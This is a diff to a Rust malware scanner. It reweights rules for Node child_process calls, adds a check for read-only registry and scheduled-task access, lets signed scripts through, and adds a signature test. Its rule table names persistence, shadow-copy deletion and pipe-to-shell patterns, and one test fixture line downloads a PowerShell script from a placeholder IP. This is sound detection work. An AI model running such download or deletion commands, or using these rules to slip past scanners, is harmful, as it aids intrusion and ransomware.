@@ -65,12 +65,16 @@ const RULE_TABLE: &[Rule] = &[
     ("currentversion\\run", 3, "persistence via registry Run key", "T1547.001"),
     ("schtasks", 2, "persistence via scheduled task", "T1053.005"),
     ("delete shadows", 5, "deletes shadow copies (ransomware)", "T1490"),
-    ("child_process", 1, "loads Node's module for starting programs", ""),
+    ("child_process", 0, "loads Node's module for starting programs", ""),
     // The sandbox trace always spells a call this way, however the script got hold of it.
-    ("child_process\").exec", 3, "starts programs (Node child_process)", "T1059"),
-    ("child_process\").spawn", 3, "starts programs (Node child_process)", "T1059"),
-    ("child_process').exec", 3, "starts programs (Node child_process)", "T1059"),
-    ("child_process').spawn", 3, "starts programs (Node child_process)", "T1059"),
+    // Every build tool starts programs, so this alone proves little: the other rules judge what it starts.
+    ("child_process\").exec(", 2, STARTS, "T1059"),
+    ("child_process\").execsync(", 2, STARTS, "T1059"),
+    ("child_process\").execfile", 2, STARTS, "T1059"),
+    ("child_process\").exec)(", 2, STARTS, "T1059"), // made into a promise first
+    ("child_process\").spawn", 2, STARTS, "T1059"),
+    ("child_process').exec", 2, STARTS, "T1059"),
+    ("child_process').spawn", 2, STARTS, "T1059"),
     ("| sh'", 3, "pipes a download into a shell", "T1059.004"),
     ("| sh\"", 3, "pipes a download into a shell", "T1059.004"),
     ("| bash", 3, "pipes a download into a shell", "T1059.004"),
@@ -228,6 +232,7 @@ const TRAITS: &[(&str, &str)] = &[
     ("tools", "VM or analysis programs running"),
     ("user", "nobody moving the mouse"),
 ];
+const STARTS: &str = "starts programs (Node child_process)";
 const ANTI_VM: &str = "looks for VMs, sandboxes or analysis tools";
 const EVASIVE: &str = "[sandbox] evasive: only acts when it thinks it is on a real PC";
 const SCRIPT_EXTS: &[&str] = &[
@@ -278,6 +283,8 @@ const MAX_READ: u64 = 16 << 20;
 const HEADER: u64 = 4096;
 /// Bigger modern scripts are app bundles, which would take minutes to rewrite.
 const MAX_CONVERT: usize = 512 << 10;
+/// A script that could have been written for one purpose, unlike an app.
+const SMALL: usize = 64 << 10;
 /// Rewriting takes seconds per script. In bigger scans, such as a whole drive, only scripts with a clear sign get it.
 const THOROUGH: usize = 2000;
 static BIG_SCAN: AtomicBool = AtomicBool::new(false);
@@ -741,6 +748,8 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
     bytes.fetch_add(buf.len() as u64, Relaxed);
 
     let web = WEB_EXTS.contains(&ext);
+    // JavaScript the sandbox can judge by what it does.
+    let js = sandbox && JS_EXTS.contains(&ext);
     let hiding = |t: &str| t.starts_with("T1027") || t == "T1140";
     // Overlapping rules share a meaning: count each meaning once, at its highest weight. Every big web bundle has light
     // signs, so there they count at most twice, hiding (long lines, eval, base64...) once: alone they never add up to a verdict.
@@ -784,14 +793,27 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
         add(&mut f, 5, format!("program disguised as .{ext}"), "T1036.008");
     }
 
+    let mut scripted = None; // where the reasons about its contents start
     if SCRIPT_EXTS.contains(&ext) && !is_own_report(&buf) {
         // Collapse "\\" so registry paths match whether written in a JS string or plain text.
         let source = strip_images(&decode(&buf));
         let text = source.to_ascii_lowercase().replace("\\\\", "\\");
+        scripted = Some(f.reasons.len());
+        let mut strong = false;
         for &(pattern, weight, why, technique) in rules() {
             if text.contains(pattern) {
-                // In web code a telling word is only a mention, until the sandbox sees the script do it.
-                add(&mut f, if web && weight == 2 { 1 } else { weight }, why.into(), technique);
+                strong |= weight >= 3;
+                let weight = match weight {
+                    // In web code a telling word is only a mention, until the sandbox sees the script do it. An editor
+                    // knows the names of all commands, and a web page has no sandbox.
+                    2.. if js => 1,
+                    2 if web => 1,
+                    // PowerShell scripts name their own language in comments and checks.
+                    2 if pattern == "powershell" && matches!(ext, "ps1" | "psm1") => 1,
+                    _ if only_reads(&text, pattern) => 0,
+                    _ => weight,
+                };
+                add(&mut f, weight, why.into(), technique);
             }
         }
         for &(words, weight, why, technique) in &local::lists().rules {
@@ -838,9 +860,9 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                 let low = layer.to_ascii_lowercase();
                 indicators(layer, &mut f.indicators);
                 for rule in rules() {
-                    let Some(at) = low.find(rule.0) else { continue };
+                    let Some(at) = low.find(rule.0).filter(|_| !text.contains(rule.0)) else { continue }; // judged already
                     // "iex" in the open is spelled out by unhide, so that alone is not hiding.
-                    let hidden = !text.contains(rule.0) && !(rule.0 == "invoke-expression" && text.contains("iex"));
+                    let hidden = !(rule.0 == "invoke-expression" && text.contains("iex"));
                     if hidden && rule.1 >= 2 {
                         hid = true;
                         let line_start = layer[..at].rfind('\n').map_or(0, |n| n + 1);
@@ -859,15 +881,16 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
         }
 
         // Only JS that hides something, mentions something odd or talks to Windows gets the sandbox.
-        let odd = f.reasons.iter().any(|r| hiding(r.2) || r.1 == ANTI_VM) || f.reasons.iter().map(|r| r.0).sum::<u32>() >= 2;
+        let odd = strong || text.contains("child_process") || f.reasons.iter().any(|r| hiding(r.2) || r.1 == ANTI_VM) || f.reasons.iter().map(|r| r.0).sum::<u32>() >= 2;
         // Reading cookies and reaching the network is enough to check whether the one goes out through the other.
         let reads_secrets = SECRETS.iter().any(|p| text.contains(p));
         let talks = ["fetch(", "sendbeacon", "new image", "xmlhttprequest", "websocket", "('http", "(\"http", "axios"].iter().any(|p| text.contains(p));
-        if sandbox && JS_EXTS.contains(&ext) && (odd || reads_secrets && talks || WINDOWS_API.iter().any(|p| text.contains(p))) {
+        if js && (odd || reads_secrets && talks || WINDOWS_API.iter().any(|p| text.contains(p))) {
             if !allowed() {
                 add(&mut f, 5, BLOCKED.into(), "");
             }
-            let clear = f.reasons.iter().any(|r| r.0 >= 2);
+            let clear = strong || f.reasons.iter().any(|r| r.0 >= 2);
+            let mut judged = false;
             let mut converted = None;
             let runs = detonate(path, file_name, "pc").and_then(|mut trace| {
                 // Modern JavaScript: rewrite it once in the kind the sandbox engine reads, and run that instead.
@@ -890,6 +913,7 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     if pc.unreadable {
                         add(&mut f, 0, "[sandbox] could not run it: newer or broken JavaScript".into(), "");
                     }
+                    judged = !pc.unreadable;
                     f.network = pc.network.clone();
                     f.touched = pc.touched.clone();
                     for (rule, _, _) in vm.hits.iter().chain(&pc.hits) {
@@ -916,6 +940,18 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                 }
                 Err(e) => add(&mut f, 0, format!("[sandbox] {e}"), ""),
             }
+            // Nobody saw what it does. In a big app the words mean nothing, in a small script they deserve a look.
+            if !judged && strong && text.len() <= SMALL {
+                add(&mut f, 2, "mentions tools that malware uses, and could not be run to check".into(), "");
+            }
+        }
+    }
+
+    // Whoever signed a script can be held to account for it, as with programs. Its name is still judged.
+    if let Some(base) = scripted.filter(|&b| f.reasons[b..].iter().map(|r| r.0).sum::<u32>() > 0) {
+        if f.reasons.iter().map(|r| r.0).sum::<u32>() >= SUSPICIOUS && allowed() && program::signed_script(path, &buf) {
+            f.reasons.truncate(base);
+            (f.evidence, f.chain, f.triggers) = Default::default();
         }
     }
 
@@ -924,6 +960,19 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
     }
     f.score = f.reasons.iter().map(|r| r.0).sum();
     Some(f)
+}
+
+/// Whether a script that names a place to start with Windows from only looks there, as support tools do.
+fn only_reads(text: &str, pattern: &str) -> bool {
+    let any = |words: &[&str]| words.iter().any(|w| text.contains(w));
+    match pattern {
+        "schtasks" => any(&["/query"]) && !any(&["/create", "/change", "/run", "/delete"]),
+        "currentversion\\run" => {
+            any(&["reg query", "reg.exe query", "get-itemproperty", "regread"])
+                && !any(&[" add ", " import ", "regedit", "new-item", "set-item", "regwrite", "setvalue", "stringvalue", "\nsp ", ";sp ", "; sp "])
+        }
+        _ => false,
+    }
 }
 
 /// One sandbox run as the rules see it.
@@ -1426,6 +1475,22 @@ new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1')
         for (words, _, _, technique) in program::signs() {
             assert!(TECHNIQUES.iter().any(|t| t.0 == *technique), "{words:?}: {technique}");
         }
+    }
+
+    #[test]
+    fn a_signature_clears_a_script_until_it_is_changed() {
+        let bytes = AtomicU64::new(0);
+        let own = Path::new(r"C:\Windows\System32\slmgr.vbs");
+        assert_eq!(scan_file(own, true, &bytes).unwrap().score, 0, "Windows' own script, signed in a catalog");
+        let dir = temp_dir("signed-script");
+        let changed = dir.join("slmgr.vbs");
+        let mut text = fs::read(own).unwrap();
+        text.extend(b"\r\n' changed\r\n");
+        fs::write(&changed, &text).unwrap();
+        assert!(scan_file(&changed, true, &bytes).unwrap().score >= SUSPICIOUS, "one line more, and it counts for nothing");
+        fs::write(&changed, [b"' SIG ' Begin signature block\r\n", text.as_slice()].concat()).unwrap();
+        assert!(scan_file(&changed, true, &bytes).unwrap().score >= SUSPICIOUS, "a made-up signature");
+        fs::remove_dir_all(&dir).unwrap();
     }
 
     #[test]
